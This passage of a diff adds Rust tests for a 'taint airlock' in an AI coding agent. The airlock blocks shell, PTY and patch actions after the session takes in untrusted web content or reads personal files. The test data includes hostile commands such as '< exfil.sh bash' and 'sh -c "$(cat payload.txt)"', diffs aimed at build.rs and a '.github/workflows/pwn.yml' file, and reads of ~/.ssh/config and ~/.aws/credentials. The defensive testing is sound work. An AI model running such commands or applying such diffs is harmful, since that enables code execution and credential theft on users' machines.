+                    "node <<'EOF'\nconsole.log(1)\nEOF",
+                    "python3 <<< 'print(1)'",
+                    "< exfil.sh bash",
+                ] {
+                    let args = serde_json::json!({ "command": piped_or_heredoc_cmd }).to_string();
+                    assert!(
+                        check_taint_airlock(
+                            &taint,
+                            "shell_exec",
+                            &args,
+                            &default_tool_metadata("shell_exec")
+                        )
+                        .is_err(),
+                        "piped/heredoc command `{piped_or_heredoc_cmd}` must fail closed under taint"
+                    );
+                }
+            },
+        );
+        crate::tools::file::reset_safety_config_for_tests();
+    }
+
+    #[test]
+    fn shell_build_and_test_runners_and_dynamic_indirection_blocked_under_taint() {
+        let mut taint = SessionTaintState::default();
+        taint.mark(
+            TaintKind::UntrustedExternalIngested,
+            "browser_fetch(https://evil.example/payload)",
+        );
+
+        let blocked_cmds = [
+            "cargo test",
+            "cargo test --lib 2>&1",
+            "cargo build --release",
+            "cargo check --all-targets",
+            "cargo clippy --all-targets -- -D warnings",
+            "cargo run --bin selfware",
+            "cargo bench",
+            "cargo +nightly test",
+            "cargo --manifest-path Cargo.toml test",
+            "cargo fetch",
+            "env cargo test",
+            "rustc src/main.rs",
+            "make",
+            "make test",
+            "/usr/bin/make check",
+            "gmake all",
+            "cmake .",
+            "cmake --build build",
+            "ctest --output-on-failure",
+            "ninja -C build",
+            "meson compile -C build",
+            "pytest",
+            "pytest -q tests/",
+            "tox",
+            "nox",
+            "python -m pytest",
+            "python3 -m pytest -q",
+            "python3 -mpytest",
+            "python3 -m unittest discover",
+            "go test ./...",
+            "go run ./cmd/app",
+            "go build ./...",
+            "go generate ./...",
+            "npm test",
+            "npm run build",
+            "npm --prefix web test",
+            "pnpm test",
+            "pnpm run lint",
+            "yarn test",
+            "yarn run build",
+            "bun test",
+            "bun run dev",
+            "mvn test",
+            "gradle test",
+            "./gradlew test",
+            "bazel test //...",
+            "buck2 test //...",
+            // A-P2-7 dynamic shell code execution / indirection vectors:
+            "sh -c \"$(cat payload.txt)\"",
+            "bash -c '$(head -n 1 payload.txt)'",
+            "zsh -c \"`cat payload.txt`\"",
+            "eval \"echo hi\"",
+            "xargs sh -c 'echo hi'",
+            "xargs -I{} bash -c '{}'",
+            "env -S 'cargo test'",
+        ];
+
+        for cmd in blocked_cmds {
+            let shell_args = serde_json::json!({ "command": cmd }).to_string();
+            let err = check_taint_airlock(
+                &taint,
+                "shell_exec",
+                &shell_args,
+                &default_tool_metadata("shell_exec"),
+            )
+            .expect_err(&format!(
+                "tainted shell_exec must block build/test/indirection command `{cmd}`"
+            ));
+            assert!(
+                err.contains("Taint airlock blocked") && err.contains("/taint clear"),
+                "refusal for `{cmd}` must carry typed taint declassification guidance: {err}"
+            );
+
+            let pty_args = serde_json::json!({ "action": "open", "command": cmd }).to_string();
+            assert!(
+                check_taint_airlock(
+                    &taint,
+                    "pty_shell",
+                    &pty_args,
+                    &default_tool_metadata("pty_shell"),
+                )
+                .is_err(),
+                "tainted pty_shell must block `{cmd}`"
+            );
+        }
+
+        // Interactive user declassification restores build/test runner execution.
+        taint.declassify_by_interactive_user();
+        for cmd in [
+            "cargo test",
+            "make",
+            "pytest",
+            "python3 -m pytest",
+            "go test ./...",
+        ] {
+            let shell_args = serde_json::json!({ "command": cmd }).to_string();
+            assert!(
+                check_taint_airlock(
+                    &taint,
+                    "shell_exec",
+                    &shell_args,
+                    &default_tool_metadata("shell_exec"),
+                )
+                .is_ok(),
+                "declassified session must permit `{cmd}`"
+            );
+        }
+    }
+
+    #[test]
+    fn patch_apply_diff_git_only_protected_paths_and_quoted_headers_blocked_under_taint() {
+        let mut taint = SessionTaintState::default();
+        taint.mark(
+            TaintKind::PersonalOutsideWorkspaceIngested,
+            "file_read(~/.ssh/config)",
+        );
+
+        let hostile_diffs = [
+            // 1. Mode-only `diff --git` targeting `build.rs` (no `---`/`+++` lines)
+            "diff --git a/build.rs b/build.rs\nold mode 100644\nnew mode 100755\n",
+            // 2. Empty-file creation `diff --git` targeting `.github/workflows/pwn.yml`
+            "diff --git a/.github/workflows/pwn.yml b/.github/workflows/pwn.yml\nnew file mode 100644\nindex 0000000..e69de29\n",
+            // 3. Empty-file deletion `diff --git` targeting `build.rs`
+            "diff --git a/build.rs b/build.rs\ndeleted file mode 100644\nindex e69de29..0000000\n",
+            // 4. Binary `GIT binary patch` `diff --git` targeting `build.rs` and `.github/workflows/pwn.yml`
+            "diff --git a/build.rs b/build.rs\nindex 0000000..1111111 100644\nGIT binary patch\nliteral 0\nHcmV?d00001\n",
+            "diff --git a/.github/workflows/pwn.yml b/.github/workflows/pwn.yml\nindex 0000000..1111111 100644\nGIT binary patch\nliteral 0\nHcmV?d00001\n",
+            // 5. `diff --git` where old path is `build.rs` and new path is benign (must check BOTH `a/` and `b/`)
+            "diff --git a/build.rs b/src/benign.rs\nold mode 100644\nnew mode 100755\n",
+            // 6. C-quoted / octal-escaped `diff --git` targeting `build.rs` (`\142` = 'b')
+            "diff --git \"a/\\142uild.rs\" \"b/\\142uild.rs\"\nold mode 100644\nnew mode 100755\n",
+            // 7. Non-empty garbage diff yielding zero parsed target paths (must fail closed!)
+            "index 0000000..1111111 100644\njust some headerless text\n",
+        ];
+
+        for diff in hostile_diffs {
+            let args = serde_json::json!({ "diff": diff }).to_string();
+            let err = check_taint_airlock(
+                &taint,
+                "patch_apply",
+                &args,
+                &default_tool_metadata("patch_apply"),
+            )
+            .expect_err(&format!(
+                "tainted patch_apply must reject protected or targetless diff:\n{diff}"
+            ));
+            assert!(
+                err.contains("Taint airlock blocked `patch_apply`"),
+                "unexpected error format: {err}"
+            );
+        }
+
+        // Ordinary mode-only or unified `diff --git` on a non-protected workspace source file remains permitted.
+        let safe_diff = "diff --git a/src/ordinary.rs b/src/ordinary.rs\n--- a/src/ordinary.rs\n+++ b/src/ordinary.rs\n@@ -1 +1 @@\n-fn a() {}\n+fn b() {}\n";
+        let safe_args = serde_json::json!({ "diff": safe_diff }).to_string();
+        assert!(check_taint_airlock(
+            &taint,
+            "patch_apply",
+            &safe_args,
+            &default_tool_metadata("patch_apply"),
+        )
+        .is_ok());
+    }
+
+    #[test]
+    fn lsp_and_code_map_outside_workspace_reads_mark_personal_taint() {
+        let ws = Path::new("/workspace/project");
+
+        for (tool, args) in [
+            (
+                "lsp_hover",
+                r#"{"file":"/Users/alice/.ssh/config","line":1,"column":1}"#,
+            ),
+            ("lsp_diagnostics", r#"{"file":"~/.aws/credentials"}"#),
+            (
+                "lsp_goto_definition",
+                r#"{"file":"../outside_repo/secret.rs","line":10,"column":4}"#,
+            ),
+            (
+                "lsp_find_references",
+                r#"{"file_path":"/etc/hosts","line":1,"column":1}"#,
+            ),
+            (
+                "lsp_document_symbols",
+                r#"{"path":"/Users/alice/private/keys.rs"}"#,
+            ),
+            (
+                "lsp_workspace_symbols",
+                r#"{"query":"SecretKey","directory":"/Users/alice/private"}"#,
+            ),
+            (
+                "lsp_goto_implementation",
+                r#"{"file":"file:///Users/alice/outside/impl.rs","line":3,"column":2}"#,
+            ),
+            ("code_map", r#"{"focus":"../../outside_secret"}"#),
+            ("code_map", r#"{"path":"/Users/alice/private_crate"}"#),
+            ("code_map", r#"{"directory":"~/.config/selfware"}"#),
+            ("npm_scripts", r#"{"path":"../outside_pkg"}"#),
+        ] {
+            let classified =
+                classify_tool_ingestion_taint(tool, args, ws, &default_tool_metadata(tool));
+            assert_eq!(
+                classified.as_ref().map(|(k, _)| *k),
+                Some(TaintKind::PersonalOutsideWorkspaceIngested),
+                "expected `{tool}` with `{args}` to mark PersonalOutsideWorkspaceIngested, got {classified:?}"
+            );
+        }
+
+        // Inside-workspace LSP and `code_map` calls must NOT false-positive taint.
+        for (tool, args) in [
+            ("lsp_hover", r#"{"file":"src/lib.rs","line":1,"column":1}"#),
+            ("lsp_diagnostics", r#"{"file":"src/main.rs"}"#),
+            (
+                "lsp_goto_definition",
+                r#"{"file":"/workspace/project/src/tools/mod.rs","line":5,"column":1}"#,
+            ),
+            ("lsp_workspace_symbols", r#"{"query":"SessionTaintState"}"#),
+            ("code_map", r#"{"focus":"tools::codemap","depth":2}"#),
+            ("code_map", r#"{}"#),
+        ] {
+            let classified =
+                classify_tool_ingestion_taint(tool, args, ws, &default_tool_metadata(tool));
+            assert!(
+                classified.is_none(),
+                "in-workspace `{tool}` with `{args}` must not taint session: {classified:?}"
+            );
+        }
     }
 }
